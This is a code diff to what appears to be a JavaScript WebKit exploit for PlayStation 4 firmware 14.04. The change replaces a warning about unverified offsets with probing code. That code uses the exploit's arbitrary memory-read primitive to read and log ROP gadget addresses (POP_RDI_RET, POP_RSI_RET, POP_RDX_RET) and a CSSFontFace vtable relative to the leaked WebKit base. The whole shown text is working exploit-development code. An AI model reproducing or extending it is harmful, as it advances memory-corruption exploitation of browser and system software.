@@ -635,17 +635,39 @@ let allDone = false,
     // 14.04 libSceNKWebKit.sprx. If the exploit aborts at [core] or the browser
     // crashes without reaching [1], these offsets are wrong for this build.
     // Dump libSceNKWebKit.sprx from your 14.04 console and diff the gadgets to fix.
-    if (key === "14.04") {
-      mark(
-        "FW-WEBKIT-14.04-NOTICE",
-        "offsets inherited from 13.52 table (NOT 14.04-verified). " +
-        "wk_expm1_builtin=0x" + (off.wk_expm1_builtin || 0).toString(16) +
-        " wk_POP_RDI_RET=0x" + (off.wk_POP_RDI_RET || 0).toString(16) +
-        " wk_CSSFontFace_vtable=0x" + (off.wk_CSSFontFace_vtable || 0).toString(16) +
-        " wk_expm1_builtin_14.00=0x" + (PS4["14.00"] && PS4["14.00"].wk_expm1_builtin || 0).toString(16) +
-        " -- if crash at [core], dump libSceNKWebKit.sprx and verify these RVAs",
-      );
+  if (key === "14.04") {
+    mark(
+      "WK1404-READ",
+      "expm1Cell=" + cell +
+      " nativeFn=" + nativeFn +
+      " wkBase=" + webkitBase +
+      " errFn=" + errorFn +
+      " lkBase=" + libkernelBase
+    );
+    const wkKeys = [
+      "wk_expm1_builtin",
+      "wk___imp___error",
+      "wk_POP_RDI_RET",
+      "wk_POP_RSI_RET",
+      "wk_POP_RDX_RET",
+      "wk_CSSFontFace_vtable",
+    ];
+    for (const k of wkKeys) {
+      const rva = off[k];
+      if (typeof rva === "number") {
+        try {
+          const addr = webkitBase.add32(rva);
+          const u32 = p.read4(addr);
+          mark("WK1404-PROBE", k + "=0x" + rva.toString(16) + " -> " + addr + " u32=0x" + (u32 >>> 0).toString(16));
+        } catch (wkErr) {
+          mark("WK1404-PROBE", k + "=0x" + rva.toString(16) + " err=" + String(wkErr));
+        }
+      } else {
+        mark("WK1404-PROBE", k + "=undefined");
+      }
+
     }
+  }
 
     mark(
       "FW-KTABLE",
